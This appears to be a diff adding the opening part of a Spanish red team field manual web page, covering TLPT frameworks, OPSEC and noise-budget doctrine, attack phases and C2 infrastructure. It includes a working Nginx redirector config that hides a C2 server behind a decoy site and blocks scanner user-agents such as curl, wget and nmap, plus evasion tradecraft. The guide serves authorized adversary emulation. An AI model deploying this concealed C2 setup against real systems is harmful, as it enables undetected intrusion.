@@ -1,0 +1,1709 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Red Team Field Manual — Guía Técnica de Campo &amp; TLPT</title>
+  <meta name="description" content="Guía de campo técnica y exhaustiva sobre Red Team: metodología, TIBER-EU, MITRE ATT&CK, fases operativas, infraestructura C2, Active Directory, Kerberos, AD CS, Pivoting, Cloud y utilidades interactivas." />
+  <link rel="preconnect" href="https://fonts.googleapis.com" />
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500;600;700&family=Space+Grotesk:wght@600;700&display=swap" rel="stylesheet" />
+  <link rel="stylesheet" href="css/styles.css" />
+</head>
+<body>
+
+  <!-- TOPBAR -->
+  <header class="topbar">
+    <div class="topbar-left">
+      <button class="icon-btn mobile-menu-btn" id="mobileMenuBtn" type="button" aria-label="Menú">☰</button>
+      <a href="#top" class="brand">
+        <span class="brand-badge">RT</span>
+        <span>Red Team Field Manual</span>
+      </a>
+      <span class="brand-sub">TLPT / ATT&amp;CK v16</span>
+    </div>
+
+    <div class="topbar-center">
+      <button class="search-trigger" id="openSearchBtn" type="button">
+        <span class="search-trigger-left">
+          <span>🔍</span>
+          <span>Buscar técnicas, comandos, MITRE, herramientas...</span>
+        </span>
+        <span class="kbd">Ctrl + K</span>
+      </button>
+    </div>
+
+    <div class="topbar-actions">
+      <button class="icon-btn accent" id="openVarsBtn" type="button" title="Configurar IPs, dominio y credenciales en todos los comandos">
+        ⚙️ <span class="hide-sm">Variables de Campo</span>
+      </button>
+      <button class="icon-btn" id="themeToggle" type="button">☀️ Modo Claro</button>
+    </div>
+  </header>
+
+  <div class="app-shell">
+    <!-- SIDEBAR NAVIGATION -->
+    <aside class="sidebar" id="sidebar" aria-label="Navegación de secciones">
+      <div class="sidebar-group">
+        <div class="sidebar-group-title">Doctrina &amp; Marco</div>
+        <a class="nav-link active" href="#sec-fundamentos"><span class="nav-num">01</span> Qué es un Red Team</a>
+        <a class="nav-link" href="#sec-opsec"><span class="nav-num">02</span> Doctrina OPSEC &amp; Noise Budget</a>
+        <a class="nav-link" href="#sec-mitre"><span class="nav-num">03</span> MITRE ATT&amp;CK &amp; Kill Chain</a>
+        <a class="nav-link" href="#sec-fases"><span class="nav-num">04</span> Fases Operativas (11)</a>
+      </div>
+
+      <div class="sidebar-group">
+        <div class="sidebar-group-title">Infraestructura &amp; Acceso</div>
+        <a class="nav-link" href="#sec-infra"><span class="nav-num">05</span> Infraestructura C2 &amp; Redirectors</a>
+        <a class="nav-link" href="#sec-recon"><span class="nav-num">06</span> OSINT &amp; Recon Externo</a>
+        <a class="nav-link" href="#sec-initial"><span class="nav-num">07</span> Acceso Inicial &amp; Phishing AiTM</a>
+      </div>
+
+      <div class="sidebar-group">
+        <div class="sidebar-group-title">Playbooks Técnicos</div>
+        <a class="nav-link" href="#sec-ad"><span class="nav-num">08</span> Active Directory &amp; Kerberos</a>
+        <a class="nav-link" href="#sec-coercion"><span class="nav-num">09</span> Coerción &amp; NTLM Relay</a>
+        <a class="nav-link" href="#sec-adcs"><span class="nav-num">10</span> AD CS (ESC1 – ESC16)</a>
+        <a class="nav-link" href="#sec-admodern"><span class="nav-num">11</span> AD Moderno: Shadow / SCCM / LAPS</a>
+        <a class="nav-link" href="#sec-lateral"><span class="nav-num">12</span> Credenciales &amp; Movimiento Lateral</a>
+        <a class="nav-link" href="#sec-pivoting"><span class="nav-num">13</span> Pivoting &amp; Tunneling</a>
+        <a class="nav-link" href="#sec-linux-cloud"><span class="nav-num">14</span> Linux, Containers &amp; Cloud</a>
+        <a class="nav-link" href="#sec-evasion"><span class="nav-num">15</span> Evasión, Maldev &amp; Purple</a>
+      </div>
+
+      <div class="sidebar-group">
+        <div class="sidebar-group-title">Guía de Campo</div>
+        <a class="nav-link" href="#sec-arsenal"><span class="nav-num">16</span> Arsenal de Herramientas</a>
+        <a class="nav-link" href="#sec-matrices"><span class="nav-num">17</span> Matrices (Puertos / Hashcat / Logs)</a>
+        <a class="nav-link" href="#sec-utilidades"><span class="nav-num">18</span> Utilidades Interactivas</a>
+        <a class="nav-link" href="#sec-checklist"><span class="nav-num">19</span> Checklist Operativo</a>
+        <a class="nav-link" href="#sec-reporting"><span class="nav-num">20</span> Reporting &amp; Purple Handover</a>
+      </div>
+    </aside>
+
+    <!-- MAIN CONTENT -->
+    <main class="main-content" id="top">
+      <div class="content-container">
+
+        <!-- HERO -->
+        <section class="hero">
+          <div class="hero-eyebrow"><span class="pulse-dot"></span> Guía Técnica de Campo · Uso Exclusivo Autorizado / TLPT</div>
+          <h1>Manual Técnico de Operaciones Red Team</h1>
+          <p>
+            Referencia operativa end-to-end para ejercicios de emulación de adversarios y pruebas de penetración guiadas por inteligencia (<strong>TLPT / TIBER-EU</strong>). Configura tus <strong>Variables de Campo</strong> arriba para adaptar automáticamente la sintaxis de todos los comandos de la guía a tu laboratorio o entorno autorizado.
+          </p>
+          <div class="hero-cta-row">
+            <a href="#sec-fases" class="btn btn-primary">Explorar Fases Operativas</a>
+            <a href="#sec-ad" class="btn btn-secondary">Playbook Active Directory</a>
+            <a href="#sec-utilidades" class="btn btn-secondary">Utilidades de Campo</a>
+          </div>
+          <div class="stats-grid">
+            <div class="stat-card">
+              <div class="stat-val">20 Secciones</div>
+              <div class="stat-label">Playbook OPSEC-First</div>
+            </div>
+            <div class="stat-card">
+              <div class="stat-val">14 Tácticas</div>
+              <div class="stat-label">MITRE ATT&amp;CK + nota OPSEC</div>
+            </div>
+            <div class="stat-card">
+              <div class="stat-val">45+ Tools</div>
+              <div class="stat-label">Arsenal con Noise Rating</div>
+            </div>
+            <div class="stat-card">
+              <div class="stat-val">Noise Budget</div>
+              <div class="stat-label">Coste de telemetría por acción</div>
+            </div>
+            <div class="stat-card">
+              <div class="stat-val">100% Static</div>
+              <div class="stat-label">Listo para GitHub Pages</div>
+            </div>
+          </div>
+        </section>
+
+        <!-- SECTION 01: FUNDAMENTOS -->
+        <section class="guide-section" id="sec-fundamentos">
+          <div class="section-header">
+            <div>
+              <span class="section-tag">Sección 01 // Conceptos Fundamentales</span>
+              <h2>¿Qué es un Red Team?</h2>
+            </div>
+            <span class="badge badge-red">Adversary Emulation</span>
+          </div>
+
+          <p>
+            Un ejercicio de <strong>Red Team</strong> es una evaluación de seguridad holística, encubierta y orientada a objetivos (<em>objective-driven</em>) que emula las <strong>Tácticas, Técnicas y Procedimientos (TTPs)</strong> de actores de amenaza reales (APTs o grupos de ciberdelincuencia relevantes para el sector de la organización). A diferencia de un pentest convencional, cuyo objetivo es enumerar el mayor número posible de vulnerabilidades dentro de un alcance acotado, el Red Team evalúa la <strong>resiliencia real de personas, procesos y tecnología</strong>: si un adversario puede comprometer activos críticos (<em>Crown Jewels</em>) y cuánto tarda el SOC (<strong>Blue Team</strong>) en detectar, investigar y contener la intrusión.
+          </p>
+
+          <div class="callout opsec">
+            <span class="callout-title">Principio "Assume Breach" y Pirámide del Dolor</span>
+            El Red Teaming moderno parte de la premisa <em>Assume Breach</em>: no basta con fortalecer el perímetro; hay que validar qué ocurre cuando un atacante ya dispone de un punto de apoyo interno. Siguiendo la <strong>Pirámide del Dolor</strong> de David Bianco, el Red Team se centra en el nivel más alto —los <strong>TTPs</strong>— obligando al Blue Team a construir detecciones conductuales duraderas en lugar de depender únicamente de hashes o IPs efímeras (IoCs).
+          </div>
+
+          <h3>Comparativa Técnica de Evaluaciones Ofensivas y Colaborativas</h3>
+          <div class="table-wrap">
+            <table>
+              <thead>
+                <tr>
+                  <th>Dimensión</th>
+                  <th>Vulnerability Assessment</th>
+                  <th>Penetration Testing (Pentest)</th>
+                  <th>Red Team / TLPT</th>
+                  <th>Purple Team</th>
+                </tr>
+              </thead>
+              <tbody>
+                <tr>
+                  <td><strong>Objetivo Principal</strong></td>
+                  <td>Identificar y clasificar vulnerabilidades conocidas (CVEs / misconfigs).</td>
+                  <td>Explotar fallos en un alcance concreto para medir impacto técnico.</td>
+                  <td>Lograr objetivos de negocio (<em>flags</em>) emulando un adversario real sin ser detectado.</td>
+                  <td>Maximizar la cobertura de detección y respuesta mediante colaboración directa.</td>
+                </tr>
+                <tr>
+                  <td><strong>Conocimiento del Blue Team</strong></td>
+                  <td>Anunciado / Programado.</td>
+                  <td>Generalmente anunciado (lista blanca habitual).</td>
+                  <td><strong>Encubierto (Zero-Knowledge)</strong>; solo conoce el <em>White Team</em>.</td>
+                  <td>Totalmente transparente e interactivo en tiempo real.</td>
+                </tr>
+                <tr>
+                  <td><strong>Alcance y Vectores</strong></td>
+                  <td>Rangos IP / Apps concretas.</td>
+                  <td>Web, API, red interna/externa delimitada.</td>
+                  <td><strong>Holístico:</strong> Tecnología + Ingeniería Social + Identidad + Cloud + Físico.</td>
+                  <td>TTPs priorizados del mapa MITRE ATT&amp;CK.</td>
+                </tr>
+                <tr>
+                  <td><strong>Ruido y OPSEC</strong></td>
+                  <td>Muy alto (escáneres automáticos).</td>
+                  <td>Medio-Alto (prioriza cobertura en poco tiempo).</td>
+                  <td><strong>Muy bajo (Stealth / Low &amp; Slow)</strong> para evitar quemar infraestructura.</td>
+                  <td>Controlado por caso de prueba atómico.</td>
+                </tr>
+                <tr>
+                  <td><strong>Métricas Clave</strong></td>
+                  <td>Nº de CVEs por severidad CVSS.</td>
+                  <td>Cadenas de explotación y hallazgos críticos.</td>
+                  <td><strong>MTTD</strong>, <strong>MTTC</strong>, rutas hacia Crown Jewels y tasa de detección.</td>
+                  <td>% de cobertura en heatmap ATT&amp;CK y nuevas reglas SIEM/EDR.</td>
+                </tr>
+              </tbody>
+            </table>
+          </div>
+
+          <h3>Marcos Regulatorios y Estándares de Referencia</h3>
+          <div class="card-grid">
+            <div class="card">
+              <div class="card-header">
+                <h4 class="card-title">TIBER-EU &amp; DORA</h4>
+                <span class="badge badge-cyan">Banco Central Europeo</span>
+              </div>
+              <p style="font-size:0.88rem;color:var(--text-secondary);margin:0;">
+                <em>Threat Intelligence-based Ethical Red Teaming</em>. Marco europeo de referencia para <strong>TLPT (Threat-Led Penetration Testing)</strong> sobre sistemas críticos en producción. Obligatorio para entidades financieras sistémicas bajo el reglamento europeo <strong>DORA</strong>. Divide el ejercicio en: Preparación, TTI (Threat Intelligence), Ejecución Red Team (mapeada a ATT&amp;CK) y Cierre / Purple Teaming.
+              </p>
+            </div>
+            <div class="card">
+              <div class="card-header">
+                <h4 class="card-title">CBEST (Reino Unido)</h4>
+                <span class="badge badge-purple">Bank of England</span>
+              </div>
+              <p style="font-size:0.88rem;color:var(--text-secondary);margin:0;">
+                Pionero desde 2016 en pruebas guiadas por inteligencia contra infraestructuras financieras críticas. Exige proveedores acreditados independientes de Inteligencia de Amenazas (TTI) y de Red Team, supervisión estricta de riesgos y ejercicios <em>live</em> contra funciones críticas de negocio.
+              </p>
+            </div>
+            <div class="card">
+              <div class="card-header">
+                <h4 class="card-title">Roles Operativos: Red / Blue / White / Purple</h4>
+                <span class="badge badge-amber">Gobernanza</span>
+              </div>
+              <p style="font-size:0.88rem;color:var(--text-secondary);margin:0;">
+                <strong>White Team:</strong> Árbitros internos que aprueban el RoE, gestionan el <em>Deconfliction</em> y custodian el <em>Kill Switch</em>.<br />
+                <strong>Red Team:</strong> Operadores que ejecutan la emulación.<br />
+                <strong>Blue Team:</strong> SOC / CERT / DFIR encargado de detectar y responder sin aviso previo.<br />
+                <strong>Purple Team:</strong> Función de convergencia post-operación.
+              </p>
+            </div>
+          </div>
+        </section>
+
+        <!-- SECTION 02: OPSEC DOCTRINE -->
+        <section class="guide-section" id="sec-opsec">
+          <div class="section-header">
+            <div>
+              <span class="section-tag">Sección 02 // Eje Central de la Operación</span>
+              <h2>Doctrina OPSEC &amp; Presupuesto de Ruido</h2>
+            </div>
+            <span class="badge badge-amber">Stealth-First</span>
+          </div>
+
+          <p>
+            En un ejercicio Red Team realista la métrica no es <em>qué puedes hacer</em>, sino <em>qué puedes hacer sin ser detectado</em>. La <strong>OPSEC (Operations Security)</strong> es el eje alrededor del cual gira cada decisión técnica de esta guía: antes de ejecutar cualquier acción, el operador evalúa su <strong>coste de telemetría</strong> (qué eventos genera) frente al valor que aporta hacia los objetivos (<em>Crown Jewels</em>). A este cálculo lo llamamos <strong>Noise Budget</strong> (presupuesto de ruido).
+          </p>
+
+          <div class="callout danger">
+            <span class="callout-title">Requisito innegociable: Autorización</span>
+            Todas las técnicas de esta guía se aplican <strong>únicamente</strong> sobre sistemas con autorización escrita explícita (RoE firmado, cartas de autorización, alcance acordado). Fuera de ese marco son ilegales. El operador trabaja siempre dentro del alcance, respeta las exclusiones y mantiene el canal de <em>Deconfliction</em> abierto 24/7.
+          </div>
+
+          <h3>Principios Rectores de OPSEC</h3>
+          <div class="card-grid">
+            <div class="card">
+              <div class="card-header"><h4 class="card-title">1. Separación de Infraestructura</h4><span class="badge badge-amber">Compartimentación</span></div>
+              <p style="font-size:0.86rem;color:var(--text-secondary);margin:0;">Phishing, C2 interactivo, C2 long-haul y exfiltración viven en infraestructuras independientes. Quemar una (bloqueo, detección) nunca debe comprometer las demás ni revelar el Team Server.</p>
+            </div>
+            <div class="card">
+              <div class="card-header"><h4 class="card-title">2. Low &amp; Slow</h4><span class="badge badge-cyan">Tempo</span></div>
+              <p style="font-size:0.86rem;color:var(--text-secondary);margin:0;">La velocidad es ruido. Sleep alto + jitter rompe el beaconing; el spraying respeta el umbral de bloqueo; la enumeración se fracciona. La paciencia derrota a la correlación temporal del SOC.</p>
+            </div>
+            <div class="card">
+              <div class="card-header"><h4 class="card-title">3. Vivir en Memoria</h4><span class="badge badge-red">In-Process</span></div>
+              <p style="font-size:0.86rem;color:var(--text-secondary);margin:0;">Evita tocar disco y evita procesos hijo (fork-and-run). BOFs y ejecución in-process reducen drásticamente la telemetría de creación de procesos (Sysmon ID 1) y de FileCreate.</p>
+            </div>
+            <div class="card">
+              <div class="card-header"><h4 class="card-title">4. Preferir Identidad sobre Exploit</h4><span class="badge badge-purple">Clean Path</span></div>
+              <p style="font-size:0.86rem;color:var(--text-secondary);margin:0;">Las rutas por configuración (ACLs, AD CS, delegación, Shadow Credentials) son limpias y estables; los exploits de memoria/kernel son ruidosos y pueden tumbar el host (impacto no autorizado).</p>
+            </div>
+            <div class="card">
+              <div class="card-header"><h4 class="card-title">5. No Suprimir, No Generar</h4><span class="badge badge-amber">Anti-Tampering</span></div>
+              <p style="font-size:0.86rem;color:var(--text-secondary);margin:0;">Apagar el EDR, parchear ETW/AMSI o borrar logs (1102) son IoCs de altísima fidelidad. La mejor evasión es no producir el evento, no limpiarlo después.</p>
+            </div>
+            <div class="card">
+              <div class="card-header"><h4 class="card-title">6. Minimización de Datos</h4><span class="badge badge-emerald">Legal / DLP</span></div>
+              <p style="font-size:0.86rem;color:var(--text-secondary);margin:0;">Se recolecta solo la prueba mínima que demuestra el objetivo (captura, fichero canary). Nunca se exfiltra PII/PCI real: es riesgo legal, de cumplimiento y dispara DLP.</p>
+            </div>
+          </div>
+
+          <div class="callout opsec">
+            <span class="callout-title">Deconfliction, Kill Switch &amp; OPSEC del Operador</span>
+            El <strong>Deconfliction</strong> permite al White Team distinguir en segundos la simulación de un incidente real (lista de IPs de origen, hashes de artefactos, cuentas de prueba). El <strong>Kill Switch</strong> detiene toda la operación de forma inmediata y verificable. Además, el operador protege su propia atribución: VPN de gestión dedicada, equipos limpios sin datos personales, comunicaciones cifradas fuera de banda y ningún artefacto que enlace la operación con el individuo o la firma fuera del reporte.
+          </div>
+
+          <h3 id="sub-noise-budget">Matriz de Presupuesto de Ruido (Noise Budget)</h3>
+          <p style="font-size:0.9rem;color:var(--text-secondary);">
+            Referencia rápida del coste de telemetría de las acciones más comunes. Úsala para decidir <em>cómo</em> lograr un objetivo con la menor huella posible.
+          </p>
+          <div class="table-wrap">
+            <table>
+              <thead>
+                <tr><th>Acción</th><th>Ruido</th><th>Telemetría que la delata</th><th>Decisión OPSEC</th></tr>
+              </thead>
+              <tbody id="opsecMatrixBody"></tbody>
+            </table>
+          </div>
+        </section>
+
+        <!-- SECTION 03: MITRE ATT&CK & KILL CHAIN -->
+        <section class="guide-section" id="sec-mitre">
+          <div class="section-header">
+            <div>
+              <span class="section-tag">Sección 03 // Taxonomía de Adversarios</span>
+              <h2>MITRE ATT&amp;CK &amp; Unified Kill Chain</h2>
+            </div>
+            <span class="badge badge-cyan">14 Tácticas Enterprise</span>
+          </div>
+
+          <p>
+            Mientras que la <strong>Cyber Kill Chain</strong> clásica de Lockheed Martin (7 fases lineales) modela el acceso inicial clásico, la <strong>Unified Kill Chain (UKC)</strong> de Paul Pols amplía el modelo a <strong>18 fases cíclicas</strong> agrupadas en <em>Initial Foothold</em>, <em>Network Propagation</em> y <em>Actions on Objectives</em>. Por su parte, <strong>MITRE ATT&amp;CK Enterprise</strong> actúa como el diccionario granular universal de tácticas (<em>el porqué</em>) y técnicas (<em>el cómo</em>). Haz clic en cualquier táctica para inspeccionar sus técnicas y señales de detección:
+          </p>
+
+          <div class="mitre-grid" id="mitreGrid"></div>
+          <div class="mitre-detail-box" id="mitreDetail"></div>
+        </section>
+
+        <!-- SECTION 03: FASES OPERATIVAS -->
+        <section class="guide-section" id="sec-fases">
+          <div class="section-header">
+            <div>
+              <span class="section-tag">Sección 04 // Ciclo de Vida Completo</span>
+              <h2>Las 11 Fases de una Operación Red Team</h2>
+            </div>
+            <div style="display:flex;gap:8px;">
+              <button class="icon-btn" id="expandAllPhases" type="button">Expandir todo</button>
+              <button class="icon-btn" id="collapseAllPhases" type="button">Colapsar todo</button>
+            </div>
+          </div>
+
+          <div class="phase-timeline">
+            <div class="phase-item open">
+              <button class="phase-trigger" type="button">
+                <span class="phase-trigger-left"><span class="phase-num">FASE 01</span><span>Scoping, RoE, Threat Modeling &amp; TTI</span></span>
+                <span class="phase-chevron">▸</span>
+              </button>
+              <div class="phase-body">
+                <p>Definición formal de objetivos (<em>Crown Jewels</em> / <em>Flags</em>), reglas de enfrentamiento (<strong>Rules of Engagement</strong>), activos excluidos (sistemas médicos, disponibilidad crítica), ventanas horarias, protocolo de <em>Deconfliction</em> (para distinguir un ataque real de la simulación) y firma de cartas de autorización.</p>
+                <p>En modelos TLPT, el equipo de <strong>Targeted Threat Intelligence (TTI)</strong> perfila 2 o 3 grupos APT reales que operan contra la industria objetivo y produce el <em>Red Team Test Plan (RTTP)</em> con escenarios mapeados a MITRE ATT&amp;CK.</p>
+              </div>
+            </div>
+
+            <div class="phase-item">
+              <button class="phase-trigger" type="button">
+                <span class="phase-trigger-left"><span class="phase-num">FASE 02</span><span>Despliegue de Infraestructura &amp; OPSEC Pre-Operacional</span></span>
+                <span class="phase-chevron">▸</span>
+              </button>
+              <div class="phase-body">
+                <p>Aprovisionamiento automatizado mediante IaC (<strong>Terraform + Ansible</strong>) de dominios envejecidos y categorizados, certificados TLS válidos, <strong>Redirectors</strong> en el borde (Nginx/Apache/CDN) y servidores C2 aislados en backend. Se separan estrictamente las infraestructuras de reconocimiento, acceso inicial, C2 interactivo (<em>long-haul</em> vs <em>short-haul</em>) y exfiltración.</p>
+              </div>
+            </div>
+
+            <div class="phase-item">
+              <button class="phase-trigger" type="button">
+                <span class="phase-trigger-left"><span class="phase-num">FASE 03</span><span>Reconocimiento Externo &amp; OSINT</span></span>
+                <span class="phase-chevron">▸</span>
+              </button>
+              <div class="phase-body">
+                <p>Mapeo silencioso de la superficie de ataque: ASNs, rangos BGP, subdominios (Certificate Transparency, DNS pasivo), tecnologías web, portales de identidad (Entra ID, Okta, ADFS), repositorios públicos con secretos filtrados, metadatos en documentos corporativos y exposiciones en motores como Shodan/Censys.</p>
+              </div>
+            </div>
+
+            <div class="phase-item">
+              <button class="phase-trigger" type="button">
+                <span class="phase-trigger-left"><span class="phase-num">FASE 04</span><span>Acceso Inicial (Initial Access)</span></span>
+                <span class="phase-chevron">▸</span>
+              </button>
+              <div class="phase-body">
+                <p>Validación controlada de vectores perimetrales definidos en el RTTP: evaluación de controles de correo e identidad, auditoría de servicios remotos expuestos (VPNs, VDI, portales SSO), pruebas de fortaleza de contraseñas respetando políticas de bloqueo (<em>low-and-slow password spraying</em>), o escenarios <em>Assume Breach</em> cuando el alcance comienza desde un puesto corporativo.</p>
+              </div>
+            </div>
+
+            <div class="phase-item">
+              <button class="phase-trigger" type="button">
+                <span class="phase-trigger-left"><span class="phase-num">FASE 05</span><span>Ejecución &amp; Establecimiento de Foothold</span></span>
+                <span class="phase-chevron">▸</span>
+              </button>
+              <div class="phase-body">
+                <p>Establecimiento de un canal de comunicaciones resiliente (C2) con intervalos de <em>Sleep</em> y <em>Jitter</em> elevados, validación de egress (HTTP/S, DNS, proxying corporativo), ejecución en memoria de módulos modulares (ej. <strong>BOFs</strong>) evitando generar procesos hijo ruidosos (<code>cmd.exe</code>, <code>powershell.exe</code>) en endpoints monitorizados por EDR.</p>
+              </div>
+            </div>
+
+            <div class="phase-item">
+              <button class="phase-trigger" type="button">
+                <span class="phase-trigger-left"><span class="phase-num">FASE 06</span><span>Evasión de Defensas &amp; OPSEC en Host</span></span>
+                <span class="phase-chevron">▸</span>
+              </button>
+              <div class="phase-body">
+                <p>Evaluación de la telemetría profunda del EDR/XDR: inspección de hooks en modo usuario (<code>ntdll.dll</code>), visibilidad de ETW/AMSI, detección de anomalías en memoria (<em>unbacked executable memory</em>), análisis de pila de llamadas (<em>call stack walking</em>) y uso responsable de binarios firmados del propio sistema (LOLBAS).</p>
+              </div>
+            </div>
+
+            <div class="phase-item">
+              <button class="phase-trigger" type="button">
+                <span class="phase-trigger-left"><span class="phase-num">FASE 07</span><span>Descubrimiento Interno &amp; Escalada de Privilegios</span></span>
+                <span class="phase-chevron">▸</span>
+              </button>
+              <div class="phase-body">
+                <p>Enumeración del host local y del directorio corporativo: permisos de servicios, ACLs de Active Directory (BloodHound), plantillas de certificados AD CS, GPOs, shares internos, roles Sudo/SUID/Capabilities en Linux, o roles IAM y metadatos en entornos Cloud/Kubernetes.</p>
+              </div>
+            </div>
+
+            <div class="phase-item">
+              <button class="phase-trigger" type="button">
+                <span class="phase-trigger-left"><span class="phase-num">FASE 08</span><span>Acceso a Credenciales &amp; Abuso de Identidad</span></span>
+                <span class="phase-chevron">▸</span>
+              </button>
+              <div class="phase-body">
+                <p>Evaluación de exposición de secretos en memoria (LSASS, cuando no está protegido por Credential Guard/PPL), almacenes DPAPI, tickets Kerberos (Kerberoasting, AS-REP Roasting, Delegación S4U/RBCD), certificados PKINIT y tokens OAuth/Refresh en Entra ID.</p>
+              </div>
+            </div>
+
+            <div class="phase-item">
+              <button class="phase-trigger" type="button">
+                <span class="phase-trigger-left"><span class="phase-num">FASE 09</span><span>Pivoting &amp; Movimiento Lateral</span></span>
+                <span class="phase-chevron">▸</span>
+              </button>
+              <div class="phase-body">
+                <p>Salto entre segmentos de red aislados (DMZ → Red Corporativa → Red de Servidores → Tier 0) mediante túneles Capa 3 (<strong>Ligolo-ng</strong>) o SOCKS5 (<strong>Chisel</strong>), validando la eficacia de la segmentación, firewalls internos y modelos de administración por capas (<em>Tiering Model</em>) a través de WinRM, WMI, DCOM, SMB o SSH.</p>
+              </div>
+            </div>
+
+            <div class="phase-item">
+              <button class="phase-trigger" type="button">
+                <span class="phase-trigger-left"><span class="phase-num">FASE 10</span><span>Persistencia, Colección &amp; Demostración de Impacto</span></span>
+                <span class="phase-chevron">▸</span>
+              </button>
+              <div class="phase-body">
+                <p>Validación de accesos duraderos documentados (tareas programadas, suscripciones WMI, claves SSH o permisos en App Registrations) y captura controlada de pruebas de acceso a las <em>Crown Jewels</em> (capturas de pantalla, metadatos o ficheros <em>canary</em>) sin alterar datos productivos reales ni interrumpir operaciones de negocio.</p>
+              </div>
+            </div>
+
+            <div class="phase-item">
+              <button class="phase-trigger" type="button">
+                <span class="phase-trigger-left"><span class="phase-num">FASE 11</span><span>Limpieza, Reporting &amp; Purple Team Handover</span></span>
+                <span class="phase-chevron">▸</span>
+              </button>
+              <div class="phase-body">
+                <p>Eliminación verificada de todos los implantes, tareas, cuentas de prueba y artefactos junto al White Team. Entrega de informe ejecutivo (narrativa Kill Chain, riesgo de negocio) e informe técnico con línea temporal UTC, mapeo MITRE ATT&amp;CK, métricas <strong>MTTD/MTTC</strong> y sesión de <strong>Purple Teaming</strong> con reglas Sigma, YARA y políticas de hardening.</p>
+              </div>
+            </div>
+          </div>
+        </section>
+
+        <!-- SECTION 04: INFRAESTRUCTURA C2 & OPSEC -->
+        <section class="guide-section" id="sec-infra">
+          <div class="section-header">
+            <div>
+              <span class="section-tag">Sección 05 // Arquitectura de Operaciones</span>
+              <h2>Infraestructura C2, Redirectors &amp; OPSEC</h2>
+            </div>
+            <span class="badge badge-amber">Ephemeral IaC</span>
+          </div>
+
+          <p>
+            Exponer directamente la IP de un servidor de Comando y Control (Team Server) provoca su detección inmediata por escáneres automáticos (Shodan, Censys) y análisis de reputación. Una arquitectura resiliente separa el tráfico entrante mediante capas de redirección inteligente:
+          </p>
+
+          <div class="arch-flow">
+            <div class="arch-node">
+              <strong>Implant / Agente</strong>
+              <small>Sleep + Jitter · TLS Profile</small>
+            </div>
+            <span class="arch-arrow">→</span>
+            <div class="arch-node">
+              <strong>CDN / Edge Proxy</strong>
+              <small>Cloudflare / Azure Front</small>
+            </div>
+            <span class="arch-arrow">→</span>
+            <div class="arch-node">
+              <strong>Nginx Redirector</strong>
+              <small>Filtra URI / UA / Decoy Site</small>
+            </div>
+            <span class="arch-arrow">→</span>
+            <div class="arch-node">
+              <strong>Team Server (Privado)</strong>
+              <small>Sliver / Havoc / Mythic</small>
+            </div>
+          </div>
+
+          <div class="card-grid">
+            <div class="card">
+              <div class="card-header"><h4 class="card-title">Sliver C2 (Bishop Fox)</h4><span class="badge badge-cyan">Go</span></div>
+              <p style="font-size:0.86rem;color:var(--text-secondary);margin:0;">Multi-operador, soporta mTLS, HTTP(S), DNS y WireGuard de forma nativa. Su gestor de paquetes <code>armory</code> permite instalar extensiones y BOFs directamente desde la consola.</p>
+            </div>
+            <div class="card">
+              <div class="card-header"><h4 class="card-title">Havoc C2</h4><span class="badge badge-red">C / C++ / Go</span></div>
+              <p style="font-size:0.86rem;color:var(--text-secondary);margin:0;">Orientado a emulación avanzada en Windows mediante su agente <em>Demon</em>, con perfiles configurables (<code>.yaotl</code>), soporte BOF y técnicas de ofuscación en memoria.</p>
+            </div>
+            <div class="card">
+              <div class="card-header"><h4 class="card-title">Mythic C2</h4><span class="badge badge-purple">Docker</span></div>
+              <p style="font-size:0.86rem;color:var(--text-secondary);margin:0;">Arquitectura en microservicios con interfaz web colaborativa, registro completo de acciones para auditoría/reporting y agentes políglotas (Apollo, Poseidon, Medusa).</p>
+            </div>
+          </div>
+
+          <div class="code-card">
+            <div class="code-header">
+              <span class="code-label"><span class="code-lang">NGINX</span> Ejemplo de Redirector Nginx con sitio señuelo (Decoy) y filtrado por URI/User-Agent</span>
+              <button class="copy-btn" type="button">Copiar</button>
+            </div>
+            <pre class="code-block"># /etc/nginx/sites-available/redirector.conf
+server {
+    listen 443 ssl http2;
+    server_name cdn.{{DOMAIN}};
+
+    ssl_certificate     /etc/letsencrypt/live/cdn.{{DOMAIN}}/fullchain.pem;
+    ssl_certificate_key /etc/letsencrypt/live/cdn.{{DOMAIN}}/privkey.pem;
+    ssl_protocols       TLSv1.2 TLSv1.3;
+
+    # Bloquear User-Agents de escáneres conocidos
+    if ($http_user_agent ~* (curl|python|wget|zgrab|censys|shodan|nmap)) {
+        return 404;
+    }
+
+    # Reenviar únicamente las rutas esperadas por el perfil C2 hacia el Team Server privado
+    location ~ ^/(api/v2/telemetry|static/assets/sync)$ {
+        proxy_pass https://10.99.0.10:8443;
+        proxy_set_header Host $host;
+        proxy_set_header X-Forwarded-For $proxy_add_x_forwarded_for;
+        proxy_ssl_verify off;
+    }
+
+    # Cualquier otra petición ve un sitio corporativo legítimo o estático (Decoy)
+    location / {
+        root /var/www/decoy_portal;
+        index index.html;
+    }
+}</pre>
+          </div>
+
+          <div class="code-card">
+            <div class="code-header">
+              <span class="code-label"><span class="code-lang">UFW / IPTABLES</span> Aislamiento estricto del Team Server backend</span>
+              <button class="copy-btn" type="button">Copiar</button>
+            </div>
+            <pre class="code-block"># El Team Server NUNCA debe aceptar tráfico directo de Internet
+sudo ufw default deny incoming
+sudo ufw default allow outgoing
+# Permitir tráfico HTTP/S SOLO desde la IP estática del Redirector
+sudo ufw allow from &lt;REDIRECTOR_PUBLIC_IP&gt; to any port 8443 proto tcp
+# Permitir acceso administrativo SOLO desde la VPN WireGuard de operadores
+sudo ufw allow in on wg0 to any port 22,31337 proto tcp
+sudo ufw enable</pre>
+          </div>
+        </section>
+
+        <!-- SECTION 05: OSINT & RECON EXTERNO -->
+        <section class="guide-section" id="sec-recon">
+          <div class="section-header">
+            <div>
+              <span class="section-tag">Sección 06 // Superficie de Ataque Externa</span>
+              <h2>OSINT, Reconocimiento &amp; Auditoría Web</h2>
+            </div>
+            <span class="badge badge-emerald">Passive → Active</span>
+          </div>
+
+          <p>
+            Antes de enviar un solo paquete directo al perímetro del cliente, el reconocimiento pasivo permite reconstruir la huella digital completa mediante Certificate Transparency, registros DNS, ASN/BGP y repositorios públicos.
+          </p>
+
+          <h3 id="sub-osint-pipeline">Pipeline OSINT &amp; Mapeo de Activos Web</h3>
+          <div class="code-card">
+            <div class="code-header">
+              <span class="code-label"><span class="code-lang">BASH</span> Pipeline de descubrimiento: Subfinder → Naabu → Httpx → Nuclei</span>
